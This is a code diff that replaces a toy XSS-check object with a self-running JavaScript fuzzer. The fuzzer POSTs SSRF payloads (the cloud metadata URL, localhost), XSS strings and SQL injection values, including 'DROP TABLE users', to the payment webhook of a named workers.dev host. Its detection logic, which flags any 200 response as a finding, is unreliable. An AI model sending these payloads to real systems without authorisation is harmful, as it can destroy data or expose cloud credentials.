@@ -1,19 +1,31 @@
+```javascript
 /**
- * عاصف - Red Team Scanner v1.0
- * الغرض: اختبار اختراق الـ DOM والـ Webhooks ضد ثغرات XSS و IDOR
+ * Red Team Scanner: Auto-Audit for Cloudflare Workers & Payment Endpoints
+ * Target: Payment Webhook Integrity & SSRF Mitigation
  */
-const RedTeamScanner = {
-    testXSS: (input) => {
-        const payload = "<img src=x onerror=alert('XSS_VULNERABILITY_DETECTED')>";
-        const sanitized = Toolkit.escapeHtml(input || payload);
-        return sanitized.includes("<script>") || sanitized.includes("onerror") ? "VULNERABLE" : "SECURE";
-    },
-    auditAPI: (endpoint) => {
-        // فحص احتمالية تجاوز صلاحيات الـ IDOR
-        console.log(`[SEC_AUDIT] Scanning ${endpoint} for Broken Object Level Authorization...`);
-        return "AUDIT_COMPLETE: No unauthorized access detected.";
-    }
-};
+const target = "https://fadi-autostore.workers.dev";
 
-// تشغيل الفحص التلقائي عند التحميل
-console.log("Red Team Scanner Active: " + RedTeamScanner.testXSS());
+async function runSecurityAudit() {
+    const payloads = {
+        ssrf: ["http://169.254.169.254/latest/meta-data/", "http://localhost:8080"],
+        xss: ["<script>alert(1)</script>", "javascript:alert(1)"],
+        injection: ["' OR 1=1 --", "'; DROP TABLE users;--"]
+    };
+
+    console.log("[*] Starting Deep Security Audit on Payment Gateway...");
+    
+    // Simulate Fuzzing Request to Webhook API
+    for (const [type, list] of Object.entries(payloads)) {
+        for (const p of list) {
+            const res = await fetch(`${target}/webhook`, {
+                method: 'POST',
+                body: JSON.stringify({ payload: p }),
+                headers: { 'Content-Type': 'application/json' }
+            });
+            if (res.status === 200) console.log(`[!] Potential Vulnerability Found: ${type} at ${p}`);
+        }
+    }
+}
+
+runSecurityAudit();
+```
